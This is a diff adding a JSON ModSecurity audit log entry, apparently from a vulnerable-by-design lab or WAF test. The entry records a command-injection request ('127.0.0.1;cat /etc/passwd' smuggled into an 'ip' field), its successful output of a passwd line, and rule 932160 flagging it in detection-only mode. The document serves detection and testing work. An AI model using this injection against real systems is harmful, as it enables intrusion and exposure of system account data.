@@ -1,0 +1,63 @@
+{
+  "transaction": {
+    "client_ip": "172.18.0.1",
+    "time_stamp": "Tue Dec 15 10:13:02 2026",
+    "server_id": "8f2c1e9a4b7d6c30",
+    "client_port": 51240,
+    "host_ip": "172.18.0.4",
+    "host_port": 8080,
+    "unique_id": "1765792382987654",
+    "request": {
+      "method": "POST",
+      "http_version": "1.1",
+      "uri": "/vulnerabilities/exec/",
+      "headers": {
+        "Host": "localhost:8080",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) wafkit/0.1",
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Content-Length": "41",
+        "Cookie": "PHPSESSID=lab7c2f1d9e; security=low"
+      },
+      "body": "ip=127.0.0.1%3Bcat+%2Fetc%2Fpasswd&Submit=Submit"
+    },
+    "response": {
+      "http_code": 200,
+      "headers": {
+        "Content-Type": "text/html; charset=utf-8",
+        "Content-Length": "4218"
+      },
+      "body": "<html><body><pre>root:x:0:0:root:/root:/bin/bash</pre></body></html>"
+    },
+    "producer": {
+      "modsecurity": "ModSecurity v3.0.12 (Linux)",
+      "connector": "ModSecurity-nginx v1.0.3",
+      "secrules": "OWASP_CRS/4.31.0",
+      "engine": "DetectionOnly"
+    },
+    "messages": [
+      {
+        "message": "Remote Command Execution: Unix Command Use",
+        "details": {
+          "match": "127.0.0.1;cat /etc/passwd",
+          "reference": "v932160,1",
+          "ruleId": "932160",
+          "file": "REQUEST-932-APPLICATION-ATTACK-RCE.conf",
+          "lineNumber": "462",
+          "data": "Matched Data: ;cat /etc/passwd found within ARGS:ip: 127.0.0.1;cat /etc/passwd",
+          "severity": "CRITICAL",
+          "verdict": "deny",
+          "tags": [
+            "application-multi",
+            "language-shell",
+            "platform-unix",
+            "attack-rce",
+            "OWASP_CRS",
+            "paranoia-level/1"
+          ]
+        }
+      }
+    ],
+    "is_interrupted": false,
+    "action": "pass"
+  }
+}
